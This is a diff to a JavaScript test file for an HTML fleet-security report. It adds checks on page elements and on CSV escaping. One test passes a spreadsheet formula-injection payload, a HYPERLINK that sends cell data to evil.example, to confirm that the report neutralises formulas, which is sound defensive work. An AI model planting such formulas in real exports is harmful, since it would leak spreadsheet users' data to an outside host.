@@ -205,6 +205,17 @@ test('fleet: inventory, shadow servers, vulnerable packages, reused secrets, tam
   assert.match(html, /Northwind &lt;Robotics&gt;/);
   assert.match(html, /Remove or upgrade mcp-remote on 1 machine/);
   assert.match(html, /Rotate 1 secret that is copied onto several machines/);
+  assert.match(html, /class="gbar"/, 'grade distribution bar');
+  assert.match(html, /data-csv="servers"/);
+  assert.match(html, /data-csv="machines"/);
+  assert.match(html, /id="copy-exec"/);
+  assert.doesNotMatch(html, /file\(s\)|duplicate\(s\)/, 'clean plurals in fleet HTML');
+  // CSV cells come from laptop configs: formulas must be neutralised for Excel and Sheets.
+  const csvCell = new Function(`${html.match(/const csvCell = [^\n]*/)[0]} return csvCell;`)();
+  assert.equal(csvCell('=HYPERLINK("http://evil.example/?"&A1,"x")'), '"\'=HYPERLINK(""http://evil.example/?""&A1,""x"")"');
+  for (const v of ['+1', '-2+3', '@SUM(A1)', '\tx']) assert.ok(csvCell(v).startsWith("'"), v);
+  assert.equal(csvCell('github'), 'github');
+  assert.equal(csvCell(3), '3');
   assert.doesNotMatch(html, /<script>[^]*<\/script>[^]*<script>/, 'one script block');
 
   // Without a fleet key, secret reuse is reported as not checked, never as "none".
